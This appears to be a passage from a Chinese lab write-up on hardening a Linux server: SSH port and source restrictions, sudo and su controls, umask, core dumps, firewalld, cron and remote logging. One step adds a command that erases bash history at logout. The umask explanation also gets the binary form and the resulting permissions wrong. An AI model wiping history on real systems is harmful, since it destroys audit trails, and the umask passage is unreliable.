+</span></span><span class="line"><span class="cl">semanage port -a -t ssh_port_t -p tcp 2222
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">这条命令使用semanage工具，它是SELinux政策管理的一部分。它的作用是向SELinux策略中添加一个新的端口定义，允许SSH服务通过非默认端口通信。具体来说：
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">-a：表示添加（add）一个新的端口定义。
+</span></span><span class="line"><span class="cl">-t ssh_port_t：指定了端口的类型（type），这里是ssh_port_t，这是SELinux为SSH服务定义的类型，确保SSH服务可以正确地使用这个端口。
+</span></span><span class="line"><span class="cl">-p tcp：指定了协议类型为TCP，因为SSH服务使用TCP协议。
+</span></span><span class="line"><span class="cl">2222：是要添加到SELinux策略中的端口号，意味着你希望SSH服务在端口2222上监听连接。
+</span></span><span class="line"><span class="cl">综合起来，这条命令告诉SELinux系统，应该允许SSH服务在TCP的2222端口上运行。
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">systemctl restart sshd
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">这条命令用于重启SSH服务（在systemd管理系统中，SSH服务的系统单元名称通常为sshd.service），目的是使之前对配置文件或端口设置的更改生效。restart操作会停止当前正在运行的SSH服务实例，然后重新启动它。在修改了SSH监听端口之后执行此操作是必要的，这样才能确保SSH服务开始在新的端口（本例中为2222）上监听连接请求。
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-6ea0b4e38933.webp">
+    <img src="/images/emergency/em-6ea0b4e38933.webp"
+         alt="Linux 系统安全加固实验：（1）更改SSH服务端口 配图 9"
+         
+         loading="lazy" decoding="async" width="1408" height="598"/>
+</a></p>
+<p>修改端口号</p>
+<p>试图用22端口远程登录此设备，结果拒绝连接。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-10c79d0003f0.webp">
+    <img src="/images/emergency/em-10c79d0003f0.webp"
+         alt="Linux 系统安全加固实验：（1）更改SSH服务端口 配图 10"
+         
+         loading="lazy" decoding="async" width="1051" height="73"/>
+</a></p>
+<h4 id="2限制ssh连接的源地址范围">（2）限制SSH连接的源地址范围</h4><p>加固要求：只允许192.168.122.0/24网段访问SSH服务。</p>
+<p>加固方法：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">vi /etc/hosts.deny  //修改配置文件，在末尾加入一行：sshd:ALL。
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-0bf817140ca0.webp">
+    <img src="/images/emergency/em-0bf817140ca0.webp"
+         alt="Linux 系统安全加固实验：（2）限制SSH连接的源地址范围 配图 11"
+         
+         loading="lazy" decoding="async" width="1095" height="459"/>
+</a></p>
+<p>保存退出。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">vi /etc/hosts.allow  //修改配置文件
+</span></span><span class="line"><span class="cl"> 
+</span></span><span class="line"><span class="cl">在末尾加入一行：sshd:192.168.122.0/255.255.255.0:allow。
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-aa4eb4770bb7.webp">
+    <img src="/images/emergency/em-aa4eb4770bb7.webp"
+         alt="Linux 系统安全加固实验：（2）限制SSH连接的源地址范围 配图 12"
+         
+         loading="lazy" decoding="async" width="1234" height="384"/>
+</a></p>
+<p>保存退出。</p>
+<h4 id="3禁用不必要的服务">（3）禁用不必要的服务</h4><p>加固要求：停止并禁用不需要的服务，如cups，减小系统的受攻击面。</p>
+<p>加固方法：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">systemctl stop cups  //停止服务
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">systemctl disable cups  //禁用服务
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-b6a99f0d60ff.webp">
+    <img src="/images/emergency/em-b6a99f0d60ff.webp"
+         alt="Linux 系统安全加固实验：（3）禁用不必要的服务 配图 13"
+         
+         loading="lazy" decoding="async" width="1437" height="664"/>
+</a></p>
+<p>查看服务是否被禁用和服务当前是否正在运行</p>
+<h4 id="4启用审计服务">（4）启用审计服务</h4><p>加固要求：启动auditd服务，并设置为开机自动运行。</p>
+<p>加固方法：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">systemctl start auditd  //手动启动服务
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">systemctl enable auditd  //设置开机自动运行
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-5f8e987bca9e.webp">
+    <img src="/images/emergency/em-5f8e987bca9e.webp"
+         alt="Linux 系统安全加固实验：（4）启用审计服务 配图 14"
+         
+         loading="lazy" decoding="async" width="1440" height="818"/>
+</a></p>
+<p>启用审计服务</p>
+<h3 id="3防权限提升">3.防权限提升</h3><h4 id="1启用sudo日志">（1）启用sudo日志</h4><p>加固要求：启用sudo日志。</p>
+<p>加固方法：</p>
+<p>第一步：创建sudo.log文件。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">touch</span> <span class="o">/</span><span class="k">var</span><span class="o">/</span><span class="nb">log</span><span class="o">/</span><span class="n">sudo</span><span class="o">.</span><span class="n">log</span>  <span class="o">//</span><span class="err">创建日志文件</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>第二步：修改rsyslog配置文件。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">vi /etc/rsyslog.conf  //在配置文件最后添加一行
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>local2.debug /var/log/sudo.log //空白处不能用空格键，必需用tab键</p>
+<p>//这行配置表示，所有来自 <code>local2</code> 设施并且其严重性级别为 <code>debug</code> 或更高级别的日志消息，都将被记录到 <code>/var/log/sudo.log</code> 文件中。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-5c0248cada34.webp">
+    <img src="/images/emergency/em-5c0248cada34.webp"
+         alt="Linux 系统安全加固实验：（1）启用sudo日志 配图 15"
+         
+         loading="lazy" decoding="async" width="1189" height="144"/>
+</a></p>
+<p>保存退出。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">systemctl restart rsyslog  //重启rsyslog服务
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>第三步：修改sudo配置文件。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">visudo  //编辑sudo配置
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>增加如下内容：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">Defaults</span> <span class="n">logfile</span><span class="o">=/</span><span class="k">var</span><span class="o">/</span><span class="nb">log</span><span class="o">/</span><span class="n">sudo</span><span class="o">.</span><span class="n">log</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">Defaults</span> <span class="n">loglinelen</span><span class="o">=</span><span class="mi">0</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">Defaults</span> <span class="o">!</span><span class="n">syslog</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">Defaults</span> <span class="n">logfile</span><span class="o">=/</span><span class="k">var</span><span class="o">/</span><span class="nb">log</span><span class="o">/</span><span class="n">sudo</span><span class="o">.</span><span class="n">log</span><span class="p">:</span> <span class="err">这个配置项指定了</span> <span class="n">sudo</span> <span class="err">命令执行的日志文件路径。当你设置这个选项后，</span><span class="n">sudo</span> <span class="err">命令的使用记录将不再发送到系统的</span> <span class="n">syslog</span><span class="err">（或</span> <span class="n">journald</span><span class="err">，取决于你的系统日志实现），而是直接记录到</span> <span class="o">/</span><span class="k">var</span><span class="o">/</span><span class="nb">log</span><span class="o">/</span><span class="n">sudo</span><span class="o">.</span><span class="n">log</span> <span class="err">文件中。这样可以方便集中查看和管理</span> <span class="n">sudo</span> <span class="err">相关的审计信息。</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">Defaults</span> <span class="n">loglinelen</span><span class="o">=</span><span class="mi">0</span><span class="p">:</span> <span class="err">这个配置项设定了日志行的最大长度为无限制（</span><span class="mi">0</span> <span class="err">表示不限制）。默认情况下，</span><span class="n">sudo</span> <span class="err">可能会截断过长的日志行以适应某些日志系统的要求。设置为</span> <span class="mi">0</span> <span class="err">意味着所有的命令输出和相关信息都将被记录，不会因为行长度问题而被截断，这对于需要完整日志记录的场景非常有用。</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">Defaults</span> <span class="o">!</span><span class="n">syslog</span><span class="p">:</span> <span class="err">这个配置项禁用了</span> <span class="n">sudo</span> <span class="err">向</span> <span class="n">syslog</span> <span class="err">发送日志的行为。使用感叹号</span> <span class="p">(</span><span class="o">!</span><span class="p">)</span> <span class="err">在前面表示否定该默认设置，即不使用</span> <span class="n">syslog</span><span class="err">。当与</span> <span class="n">logfile</span> <span class="err">配置一起使用时，它确保</span> <span class="n">sudo</span> <span class="err">日志完全由指定的文件（如</span> <span class="o">/</span><span class="k">var</span><span class="o">/</span><span class="nb">log</span><span class="o">/</span><span class="n">sudo</span><span class="o">.</span><span class="n">log</span><span class="err">）管理，而不是同时记录到</span> <span class="n">syslog</span> <span class="err">中，避免了日志的重复记录。</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>保存退出。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-a2db9a8a92c3.webp">
+    <img src="/images/emergency/em-a2db9a8a92c3.webp"
+         alt="Linux 系统安全加固实验：（1）启用sudo日志 配图 16"
+         
+         loading="lazy" decoding="async" width="1440" height="63"/>
+</a></p>
+<p>查看sudu日志文件</p>
+<h4 id="2限制su的使用">（2）限制su的使用</h4><p>加固要求：除了user1用户之外，其它用户禁止使用su命令。</p>
+<p>加固方法：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">vi /etc/pam.d/su  //编辑配置文件
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>取消下面行的注释</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-098235a9137a.webp">
+    <img src="/images/emergency/em-098235a9137a.webp"
+         alt="Linux 系统安全加固实验：（2）限制su的使用 配图 17"
+         
+         loading="lazy" decoding="async" width="1252" height="220"/>
+</a></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">auth required pam_wheel.so use_uid
+</span></span><span class="line"><span class="cl">//这行配置意味着只有属于wheel组的用户才能使用su命令。pam_wheel.so是PAM的一个模块，专门用于控制su命令的访问权限。use_uid选项意味着检查实际用户ID是否属于wheel组，而不是有效用户ID（即通过su或sudo获得的临时提升的权限）。
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>保存退出。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">vi /etc/group  //编辑配置文件
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">将user1加入wheel组：wheel:x:10:user1。
+</span></span><span class="line"><span class="cl">这里，wheel是组名，x代表加密的密码字段（对于组而言通常为空，因为组不使用密码），10是GID（组ID），user1表示用户user1是该组的成员。
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-75bb81a2ba25.webp">
+    <img src="/images/emergency/em-75bb81a2ba25.webp"
+         alt="Linux 系统安全加固实验：（2）限制su的使用 配图 18"
+         
+         loading="lazy" decoding="async" width="394" height="102"/>
+</a></p>
+<p>保存退出。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-b3de9fda048e.webp">
+    <img src="/images/emergency/em-b3de9fda048e.webp"
+         alt="Linux 系统安全加固实验：（2）限制su的使用 配图 19"
+         
+         loading="lazy" decoding="async" width="483" height="136"/>
+</a></p>
+<p>普通用户身份登录后执行su命令</p>
+<h4 id="3管理suidsgid文件">（3）管理suid/sgid文件</h4><p>加固要求：系统中存在设置了suid的vim程序（/usr/bin/vim），存在提权风险，要求取消该程序文件的suid权限。</p>
+<p>加固方法：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">chmod u-s /usr/bin/vim
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-fdd85980011b.webp">
+    <img src="/images/emergency/em-fdd85980011b.webp"
+         alt="Linux 系统安全加固实验：（3）管理suid/sgid文件 配图 20"
+         
+         loading="lazy" decoding="async" width="1005" height="103"/>
+</a></p>
+<p>管理suid/sgid</p>
+<h4 id="4设置严格的umask">（4）设置严格的umask</h4><p>加固要求：将用户默认的umask值设置为027。</p>
+<blockquote>
+<ul>
+<li>
+<p><strong>umask</strong> 是一个用于确定新创建文件和目录默认权限的掩码。它是一个八进制数值，用来从文件或目录的默认最大权限中减去相应的权限位。</p>
+</li>
+<li>
+<p>027</p>
+<p>转换成二进制为</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">000 010 011
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>，对应于文件权限的用户、组和其他三个类别。</p>
+<ul>
+<li>用户（属主）：000，表示没有权限被屏蔽，所以默认拥有全部权限（6）。</li>
+<li>组（属组）：010，屏蔽了写权限，所以默认权限为读和执行（4）。</li>
+<li>其他（其他人）：011，屏蔽了写和执行权限，所以默认只有读权限（2）。</li>
+</ul>
+</li>
+</ul>
+</blockquote>
+<p>加固方法：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">第一步：vi /etc/bashrc  //将umask参数的值改为027，保存退出。
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-c9315ba9e280.webp">
+    <img src="/images/emergency/em-c9315ba9e280.webp"
+         alt="Linux 系统安全加固实验：（4）设置严格的umask 配图 21"
+         
+         loading="lazy" decoding="async" width="1282" height="322"/>
+</a></p>
+<p>在bashrc中将umask参数的值改为027</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">第二步：vi /etc/profile  //将umask参数的值改为027，保存退出。
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-e3ba9dce4ae8.webp">
+    <img src="/images/emergency/em-e3ba9dce4ae8.webp"
+         alt="Linux 系统安全加固实验：（4）设置严格的umask 配图 22"
+         
+         loading="lazy" decoding="async" width="1234" height="325"/>
+</a></p>
+<p>在profile中将umask参数的值改为027</p>
+<p>任意用户创建文件</p>
+<h4 id="5注销时清除历史命令">（5）注销时清除历史命令</h4><p>加固要求：用户注销时清除该用户的历史命令。</p>
+<p>加固方法：</p>
+<p>//注销时清除root用户的历史命令</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">vi /root/.bash_profile  //编辑配置文件，在文档末尾加入下面的命令。
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">echo &gt; /root/.bash_history
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">//echo &gt; /root/.bash_history: 这条命令的作用是将一个空字符串输出（echo）到/root/.bash_history文件中。由于使用了&gt;操作符，这实际上会覆盖该文件的内容，使得原本记录在.bash_history中的命令历史被清空。
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-1555501d1cd6.webp">
+    <img src="/images/emergency/em-1555501d1cd6.webp"
+         alt="Linux 系统安全加固实验：（5）注销时清除历史命令 配图 23"
+         
+         loading="lazy" decoding="async" width="508" height="139"/>
+</a></p>
+<p>保存退出。</p>
+<p>//注销时清除user1用户的历史命令</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">vi /home/user1/.bash_profile //编辑配置文件，在文档末尾加入下面的命令。
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">echo &gt; /home/user1/.bash_history
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-781ff894fc5f.webp">
+    <img src="/images/emergency/em-781ff894fc5f.webp"
+         alt="Linux 系统安全加固实验：（5）注销时清除历史命令 配图 24"
+         
+         loading="lazy" decoding="async" width="625" height="105"/>
+</a></p>
+<p>保存退出。</p>
+<p>//编辑用户配置模板，这样以后创建的用户在注销时也会删除历史命令。</p>
+<p>vi /etc/skel/.bash_profile //编辑配置文件，在文档末尾加入下面的命令。</p>
+<p>echo &gt; $HOME/.bash_history</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-de8b0a3dbf70.webp">
+    <img src="/images/emergency/em-de8b0a3dbf70.webp"
+         alt="Linux 系统安全加固实验：（5）注销时清除历史命令 配图 25"
+         
+         loading="lazy" decoding="async" width="540" height="85"/>
+</a></p>
+<p>保存退出。</p>
+<h4 id="6禁用coredump">（6）禁用coredump</h4><p>加固要求：禁用系统的core dump功能。</p>
+<p>加固方法：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">vi /etc/security/limits.conf  //编辑配置文件
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>在文件末尾加入：* hard core 0，保存退出。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-2a41f6128910.webp">
+    <img src="/images/emergency/em-2a41f6128910.webp"
+         alt="Linux 系统安全加固实验：（6）禁用coredump 配图 26"
+         
+         loading="lazy" decoding="async" width="316" height="106"/>
+</a></p>
+<blockquote>
+<p>这一行配置意味着对所有用户（* 表示所有用户），设置硬限制（hard）核心文件大小为0字节。核心转储文件是在程序崩溃时由操作系统生成的，其中可能包含敏感信息或程序状态。将大小设置为0可以有效防止任何核心转储文件的生成，从而保护系统免受潜在的信息泄露风险。</p>
+</blockquote>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">vi /etc/sysctl.conf  //编辑配置文件
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-b2c8faa30f9d.webp">
+    <img src="/images/emergency/em-b2c8faa30f9d.webp"
+         alt="Linux 系统安全加固实验：（6）禁用coredump 配图 27"
+         
+         loading="lazy" decoding="async" width="958" height="115"/>
+</a></p>
+<p>加入内容：fs.suid_dumpable = 0，保存退出。</p>
+<blockquote>
+<p><code>fs.suid_dumpable</code> 内核参数控制了当设置了SUID或SGID权限的程序崩溃时，是否允许生成核心转储文件。设置为0表示不允许这样的程序在崩溃时生成核心转储，这对于提升系统安全性尤为重要，因为SUID/SGID程序以提升的权限运行，其核心转储可能包含敏感数据或系统状态信息。</p>
+</blockquote>
+<p>重启后参数生效：sysctl -w fs.suid_dumpable=0 //参数立即生效</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-a97b3494b205.webp">
+    <img src="/images/emergency/em-a97b3494b205.webp"
+         alt="Linux 系统安全加固实验：（6）禁用coredump 配图 28"
+         
+         loading="lazy" decoding="async" width="885" height="130"/>
+</a></p>
+<p>禁用coredump</p>
+<h3 id="4防木马后门">4.防木马后门</h3><h4 id="1开启网络防火墙firewalld">（1）开启网络防火墙firewalld</h4><p>加固要求：</p>
+<p>开启网络防火墙，只允许远程主机访问本地的特定端口，如22和80端口。</p>
+<p>加固方法：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">systemctl start firewalld  //启动firewalld服务
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">systemctl enable firewalld  //设置服务开机自启
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">firewall-cmd --add-service=http  //允许访问http服务
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">firewall-cmd --add-service=http --permanent  //持久化（写入配置文件）
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">firewall-cmd --add-service=ssh
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">firewall-cmd --add-service=ssh --permanent
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">firewall-cmd --remove-service=dhcpv6-client  //删除不需要的服务
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">firewall-cmd --remove-service=dhcpv6-client --permanent
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">firewall-cmd --list-service  //查看firewalld允许的服务
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">firewall-cmd --list-service --permanent  //查看配置文件允许的服务
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-15f9a2265f84.webp">
+    <img src="/images/emergency/em-15f9a2265f84.webp"
+         alt="Linux 系统安全加固实验：（1）开启网络防火墙firewalld 配图 29"
+         
+         loading="lazy" decoding="async" width="1440" height="676"/>
+</a></p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-ca20fb99a96a.webp">
+    <img src="/images/emergency/em-ca20fb99a96a.webp"
+         alt="Linux 系统安全加固实验：（1）开启网络防火墙firewalld 配图 30"
+         
+         loading="lazy" decoding="async" width="1018" height="457"/>
+</a></p>
+<p>nmap扫描查看</p>
+<h4 id="2限制crontab使用者">（2）限制crontab使用者</h4><p>加固要求：禁止root之外的用户以crontab方式运行计划任务。</p>
+<p>加固方法：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">touch /etc/cron.allow &amp;&amp; vi /etc/cron.allow  //创建并编辑文件
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>在文件的第一行写入root，保存退出。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-508b8466b576.webp">
+    <img src="/images/emergency/em-508b8466b576.webp"
+         alt="Linux 系统安全加固实验：（2）限制crontab使用者 配图 31"
+         
+         loading="lazy" decoding="async" width="927" height="94"/>
+</a></p>
+<p>普通用户尝试创建crontab任务</p>
+<h3 id="5防痕迹清除">5.防痕迹清除</h3><h4 id="1启用rsyslog服务">（1）启用rsyslog服务</h4><p>加固要求：启动rsyslog服务并设置为开机自动运行。</p>
+<p>加固方法：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">systemctl enable rsyslog  //设置自动启动
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">systemctl start rsyslog  //手动启动服务
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>在/var/log/messages文件看到相应的日志</p>
+<h4 id="2配置远程日志服务器">（2）配置远程日志服务器</h4><p>加固要求：配置远程rsyslog日志服务器。</p>
+<p>加固方法：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">vi /etc/rsyslog.conf  //编辑配置文件，在末尾加入一行：*.* @192.168.242.1
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>作用是将全部日志转发到192.168.242.1的UDP 514端口。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-864d116123c4.webp">
+    <img src="/images/emergency/em-864d116123c4.webp"
+         alt="Linux 系统安全加固实验：（2）配置远程日志服务器 配图 32"
+         
+         loading="lazy" decoding="async" width="748" height="135"/>
+</a></p>
+<p>保存退出。</p>
